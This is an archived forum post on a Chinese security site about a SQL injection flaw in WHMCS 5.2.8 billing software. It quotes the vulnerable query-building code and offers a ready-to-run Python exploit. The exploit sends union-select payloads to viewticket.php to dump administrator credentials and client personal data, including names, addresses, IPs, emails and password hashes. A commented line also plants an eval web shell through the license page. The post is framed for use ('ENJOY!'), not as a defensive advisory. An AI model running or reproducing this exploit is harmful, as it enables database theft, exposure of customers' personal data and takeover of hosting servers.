@@ -1,0 +1,231 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>WHMCS 5.2.8 Vulnerability</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>WHMCS 5.2.8 Vulnerability</h1>
+
+<div class="meta">
+
+作者：sniffer
+
+<br>
+
+发布时间：2013-10-20 18:02:11
+
+<br>
+
+浏览：4689
+
+&nbsp;&nbsp;
+
+评论：4
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">WHMCS 5.2.8 Vulnerability</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-10-20 18:02:11</span>
+<span class="meta_comments"><a href="articles-24597.html#comments">4</a></span>
+                        <span class="meta_author"><a href="members-profile-6438.html" title="sniffer" rel="author" class="article-meta-data"><i class="fa fa-user"></i>sniffer</a></span>
+                        <span class="meta_eyes">4689</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">Here We Go again Po0r WHMCS new version again got exploited!<br>
+<br>
+THIS TIME IT'S again the same mistake in <br>
+<br>
+/includes/dbfunctions.php<br>
+<br>
+WE Can manipulate the GET/POST variables and end up with something like $key = array('sqltype' =&gt; 'TABLEJOIN', 'value' = '[SQLI]');<br>
+<br>
+FROM THIS VULNERABILITY<br>
+WE CAN EVEN change /configuration.php whatever we want (PHP code included)<div id="code0"><pre><code class="php">&lt;?php<br>
+function select_query($table, $fields, $where, $orderby = '', $orderbyorder = '', $limit = '', $innerjoin = '') {<br>
+&nbsp; &nbsp; global $CONFIG;<br>
+&nbsp; &nbsp; global $query_count;<br>
+&nbsp; &nbsp; global $mysql_errors;<br>
+&nbsp; &nbsp; global $whmcsmysql;<br>
+&nbsp; &nbsp; if (!$fields) {<br>
+&nbsp; &nbsp; $fields = '*';<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; $query = 'SELECT ' . $fields . ' FROM ' . db_make_safe_field($table);<br>
+&nbsp; &nbsp; if ($innerjoin) {<br>
+&nbsp; &nbsp; $query .= ' INNER JOIN ' . db_escape_string($innerjoin);<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; if ($where) {<br>
+&nbsp; &nbsp; if (is_array($where)) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$criteria = array();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;foreach ($where as $origkey =&gt; $value) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$key = db_make_safe_field($origkey);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (is_array($value)) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if ($key == 'default') {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$key = '`default`';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if ($value['sqltype'] == 'LIKE') {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$criteria[] = $key . ' LIKE \'%' . db_escape_string($value['value']) . '%\'';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;continue;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if ($value['sqltype'] == 'NEQ') {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$criteria[] = $key . '!=\'' . db_escape_string($value['value']) . '\'';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;continue;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if ($value['sqltype'] == '&gt;') {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$criteria[] = $key . '&gt;' . db_escape_string($value['value']);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;continue;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if ($value['sqltype'] == '&lt;') {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$criteria[] = $key . '&lt;' . db_escape_string($value['value']);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;continue;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if ($value['sqltype'] == '&lt;=') {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$criteria[] = $origkey . '&lt;=' . db_escape_string($value['value']);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;continue;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if ($value['sqltype'] == '&gt;=') {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$criteria[] = $origkey . '&gt;=' . db_escape_string($value['value']);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;continue;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if ($value['sqltype'] == 'TABLEJOIN') {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$criteria[] = $key . '=' . db_escape_string($value['value']);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;continue;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if ($value['sqltype'] == 'IN') {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$criteria[] = $key . ' IN (\'' . implode('\',\'', db_escape_array($value['values'])) . '\')';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;continue;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;continue;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+[...]<br>
+?&gt;<br>
+?&gt;</code></pre></div>SO Re-edit Your Previous WHMCS.py exploit script and ENJOY!<br>
+<br>
+Exp：<div id="code1"><pre><code class="py">#!/usr/bin/env python<br>
+# 2013/10/18 - WHMCS &lt;=5.2.8 SQL Injection<br>
+# [url]http://localhost.re/p/whmcs-528-vulnerability[/url]<br>
+<br>
+url = 'http://client.target.com/' <br>
+<br>
+import urllib, re, sys<br>
+from urllib2 import Request, urlopen<br>
+ua = "Mozilla/5.0 (Windows NT 6.2; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/30.0.1599.17 Safari/537.36"<br>
+<br>
+def exploit(sql):<br>
+&nbsp; &nbsp; &nbsp; &nbsp; sqlUnion = '-1 union select 1,0,0,0,0,0,0,0,0,0,0,%s,0,0,0,0,0,0,0,0,0,0,0#' % sql<br>
+&nbsp; &nbsp; &nbsp; &nbsp; print "Doing stuff: %s" % sqlUnion<br>
+&nbsp; &nbsp; &nbsp; &nbsp; #you could exploit any file that does a select, I randomly chose viewticket.php<br>
+&nbsp; &nbsp; &nbsp; &nbsp; r = urlopen(Request('%sviewticket.php' % url, data="tid[sqltype]=TABLEJOIN&amp;tid[value]=%s" % sqlUnion, headers={"User-agent": ua})).read()<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return re.search(r'&lt;div class="clientmsg"&gt;(.*?)&lt;/div&gt;', r, re.DOTALL).group(1).strip()<br>
+<br>
+#get admins<br>
+print exploit('(SELECT GROUP_CONCAT(id,0x3a,username,0x3a,email,0x3a,password SEPARATOR 0x2c20) FROM tbladmins)')<br>
+<br>
+#get users<br>
+count = int(exploit('(SELECT COUNT(id) FROM tblclients)'))<br>
+print "User count %d" % count<br>
+for i in range(count):&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; print exploit('(SELECT CONCAT(id,0x3a,firstname,0x3a,lastname,0x3a,address1,0x3a,address2,0x3a,city,0x3a,country,0x3a,ip,0x3a,email,0x3a,password) FROM tblclients LIMIT %d,1)' % i)<br>
+<br>
+#are you evil? yes, you are!<br>
+#php = "1';eval($_REQUEST['lol_whmcs']);#"<br>
+#r = urlopen(Request('%sadmin/licenseerror.php?updatekey=true&amp;whitelisted=1&amp;newlicensekey=%s&amp;match=1&amp;username[sqltype]=TABLEJOIN&amp;username[value]=-1||1=1%%23' % (url, urllib.quote_plus(php)), headers={"User-agent": ua})).read()</code></pre></div>Original Source :<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.localhost.re%2Fp%2Fwhmcs-528-vulnerability" target="_blank">WHMCS 5.2.8 Vulnerability ? localhost</a></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/64/38_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6438.html"><span>sniffer</span></a><span class="posts">34篇文章</span><span class="posts">124篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
